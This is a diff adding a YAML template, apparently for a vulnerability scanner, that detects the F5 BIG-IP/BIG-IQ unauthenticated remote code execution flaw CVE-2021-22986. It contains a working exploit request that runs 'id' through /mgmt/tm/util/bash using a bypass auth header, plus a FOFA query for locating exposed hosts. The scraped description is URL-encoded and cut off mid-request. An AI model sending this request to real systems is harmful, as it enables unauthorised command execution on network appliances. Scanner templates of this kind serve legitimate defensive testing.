@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5125'
+Name: 'F5-BIG-IP_BIG-IQ未授权RCE(CVE-2021-22986)'
+CVEId: 'CVE-2021-22986'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/mgmt/tm/util/bash'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:86.0) Gecko/20100101 Firefox/86.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+      Authorization: Basic YWRtaW46QVNhc1M=
+      X-F5-Auth-Token: 
+    PostData: |-
+      {"command":"run","utilCmdArgs":"-c id"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】F5-BIG-IP_BIG-IQ未授权RCE(CVE-2021-22986)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EF5-BIG-IP/BIG-IQ未授权RCE(CVE-2021-22986)%3C/h1%3E
+  %3Cp%3E%3Cstrong%3E0x01 F5简介%3C/strong%3E%3Cbr%3E
+  F5 BIG-IP是美国 F5 公司的一款集成了网络流量管理、应用程序安全管理、负载均衡等功能的应用交付平台。%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x02 漏洞概述%3C/strong%3E%3C/h3%3E
+  %3Cp%3EF5 BIG-IP/BIG-IQ iControl REST 未授权远程代码执行漏洞中，未经身份验证的攻击者可通过iControl REST接口，构造恶意请求，执行任意系统命令。%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x03 影响版本%3C/strong%3E%3C/h3%3E
+  %3Cp%3EF5 BIG-IP 16.0.0-16.0.1%3Cbr%3E
+  F5 BIG-IP 15.1.0-15.1.2%3Cbr%3E
+  F5 BIG-IP 14.1.0-14.1.3.1%3Cbr%3E
+  F5 BIG-IP 13.1.0-13.1.3.5%3Cbr%3E
+  F5 BIG-IP 12.1.0-12.1.5.2%3Cbr%3E
+  F5 BIG-IQ 7.1.0-7.1.0.2%3Cbr%3E
+  F5 BIG-IQ 7.0.0-7.0.0.1%3Cbr%3E
+  F5 BIG-IQ 6.0.0-6.1.0%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x04 漏洞复现%3C/strong%3E%3C/h3%3E
+  %3Ch4%3E1）FOFA搜索语句%3C/h4%3E
+  %3Cp%3Ecity="Guiyang" && title="BIG-IP"%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718528606964957.png" alt="image"%3E%3C/p%3E
+  %3Ch4%3E2）登录界面%3C/h4%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528606256288.png" alt="image"%3E%3C/p%3E
+  %3Ch4%3E3）利用POC%3C/h4%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /mgmt/tm/util/bash HTTP/1.1
+  Host: your_ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:86.0) Gecko/20100101 Firefox/86.0
+  Accept
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7268）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107268
+  https://github.com/Al1ex/CVE-2021-22986
+  https://github.com/Al1ex/CVE-2021-22986%3C/a%3E%3C/p%3E
+  https://www.yuque.com/lemonlove7/wiki/ng72zp3tx7v3kvgg
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F5-BIG-IP_BIG-IQ未授权RCE(CVE-2021-22986)
+    Description: |
+      【语料描述】F5-BIG-IP_BIG-IQ未授权RCE(CVE-2021-22986)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EF5-BIG-IP/BIG-IQ未授权RCE(CVE-2021-22986)%3C/h1%3E
+      %3Cp%3E%3Cstrong%3E0x01 F5简介%3C/strong%3E%3Cbr%3E
+      F5 BIG-IP是美国 F5 公司的一款集成了网络流量管理、应用程序安全管理、负载均衡等功能的应用交付平台。%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x02 漏洞概述%3C/strong%3E%3C/h3%3E
+      %3Cp%3EF5 BIG-IP/BIG-IQ iControl REST 未授权远程代码执行漏洞中，未经身份验证的攻击者可通过iControl REST接口，构造恶意请求，执行任意系统命令。%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x03 影响版本%3C/strong%3E%3C/h3%3E
+      %3Cp%3EF5 BIG-IP 16.0.0-16.0.1%3Cbr%3E
+      F5 BIG-IP 15.1.0-15.1.2%3Cbr%3E
+      F5 BIG-IP 14.1.0-14.1.3.1%3Cbr%3E
+      F5 BIG-IP 13.1.0-13.1.3.5%3Cbr%3E
+      F5 BIG-IP 12.1.0-12.1.5.2%3Cbr%3E
+      F5 BIG-IQ 7.1.0-7.1.0.2%3Cbr%3E
+      F5 BIG-IQ 7.0.0-7.0.0.1%3Cbr%3E
+      F5 BIG-IQ 6.0.0-6.1.0%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x04 漏洞复现%3C/strong%3E%3C/h3%3E
+      %3Ch4%3E1）FOFA搜索语句%3C/h4%3E
+      %3Cp%3Ecity="Guiyang" && title="BIG-IP"%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718528606964957.png" alt="image"%3E%3C/p%3E
+      %3Ch4%3E2）登录界面%3C/h4%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528606256288.png" alt="image"%3E%3C/p%3E
+      %3Ch4%3E3）利用POC%3C/h4%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /mgmt/tm/util/bash HTTP/1.1
+      Host: your_ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:86.0) Gecko/20100101 Firefox/86.0
+      Accept
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7268）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7268)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7268). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
